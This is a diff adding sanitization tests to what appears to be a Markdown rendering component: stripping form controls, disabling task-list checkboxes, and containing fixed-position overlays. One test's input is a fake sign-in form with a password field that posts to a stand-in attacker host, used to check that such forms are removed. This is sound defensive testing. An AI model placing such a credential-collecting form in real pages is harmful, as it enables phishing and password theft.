@@ -65,3 +65,40 @@ test('does not load math resources when trust is inherited from a polluted proto
     }
   }
 })
+
+test('drops form controls a document could use to pose as a sign-in form', () => {
+  const view = render(
+    <Markdown baseUrl='https://plugins.example/readme/'>
+      {
+        '<form action="https://evil.example/collect"><input name="p" type="password"><textarea></textarea><select><option>a</option></select><button>Sign in</button></form>\n\nAfter the form'
+      }
+    </Markdown>
+  )
+
+  expect(view.container.querySelector('form')).toBeNull()
+  expect(view.container.querySelector('input')).toBeNull()
+  expect(view.container.querySelector('textarea')).toBeNull()
+  expect(view.container.querySelector('select')).toBeNull()
+  expect(view.container.querySelector('button')).toBeNull()
+  expect(view.container).toHaveTextContent('After the form')
+})
+
+test('keeps task list checkboxes, disabled', () => {
+  const view = render(
+    <Markdown>{'- [x] done\n- [ ] open\n\n<input type="checkbox">'}</Markdown>
+  )
+
+  const boxes = view.getAllByRole('checkbox')
+  expect(boxes).toHaveLength(3)
+  boxes.forEach((box) => expect(box).toBeDisabled())
+  expect(boxes[0]).toBeChecked()
+})
+
+test('contains positioned content inside the document box', () => {
+  const view = render(
+    <Markdown>{'<div style="position:fixed;inset:0">overlay</div>'}</Markdown>
+  )
+
+  const root = view.container.firstElementChild as HTMLElement
+  expect(root.className).toContain('[contain:paint]')
+})
